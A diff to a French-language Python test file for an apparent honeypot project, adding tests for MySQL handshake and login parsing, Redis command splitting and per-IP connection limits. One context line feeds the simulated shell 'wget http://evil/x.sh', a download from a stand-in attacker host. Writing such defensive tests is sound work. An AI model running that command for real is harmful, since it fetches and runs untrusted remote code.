@@ -100,3 +100,48 @@ def test_detecteur_insensible_a_la_casse_pour_les_commandes_texte():
 def test_ssh_simule_commande_connue_et_inconnue():
     assert executer_commande_simulee("whoami") == "root"
     assert "command not found" in executer_commande_simulee("wget http://evil/x.sh")
+
+
+# ---------- paquets binaires ----------
+
+def test_handshake_mysql_longueur_coherente():
+    from src.services.honeypot_mysql import construire_erreur_acces, construire_handshake
+    for paquet in (construire_handshake(), construire_erreur_acces("root", "1.2.3.4")):
+        assert int.from_bytes(paquet[:3], "little") == len(paquet) - 4
+
+
+def test_analyse_login_mysql():
+    from src.services.honeypot_mysql import analyser_login
+    contenu = (b"\x0d\xa2\x0a\x00" + b"\x00\x00\x00\x01" + b"\x21" + b"\x00" * 23
+               + b"root\x00" + b"\x03abc" + b"mabase\x00")
+    paquet = len(contenu).to_bytes(3, "little") + b"\x01" + contenu
+    assert analyser_login(paquet) == {"utilisateur": "root", "hash_mot_de_passe": "616263", "base": "mabase"}
+
+
+def test_analyse_login_mysql_paquet_tronque_ne_plante_pas():
+    from src.services.honeypot_mysql import analyser_login
+    assert analyser_login(b"\x20\x00\x00\x01\x85") == {}
+
+
+def test_bannieres_generiques_en_octets():
+    from src.services.honeypot_generique import SERVICES_TEXTE
+    for nom, infos in SERVICES_TEXTE.items():
+        assert isinstance(infos["banniere"], bytes), nom
+
+
+def test_redis_decoupage_resp_et_inline():
+    from src.services.honeypot_redis import decouper_commandes
+    commandes, reste = decouper_commandes(b"*1\r\n$4\r\nPING\r\nSET a b\r\n*2\r\n$3\r\nGET")
+    assert commandes == [["PING"], ["SET", "a", "b"]]
+    assert reste == b"*2\r\n$3\r\nGET"  #commande incomplète gardée pour le prochain paquet
+
+
+def test_limite_connexions_par_ip(monkeypatch):
+    from src.core import serveur
+    monkeypatch.setenv("MAX_CONNEXIONS_PAR_IP", "2")
+    assert serveur._prendre_place("9.9.9.9") and serveur._prendre_place("9.9.9.9")
+    assert not serveur._prendre_place("9.9.9.9")
+    serveur._liberer_place("9.9.9.9")
+    assert serveur._prendre_place("9.9.9.9")
+    serveur._liberer_place("9.9.9.9")
+    serveur._liberer_place("9.9.9.9")
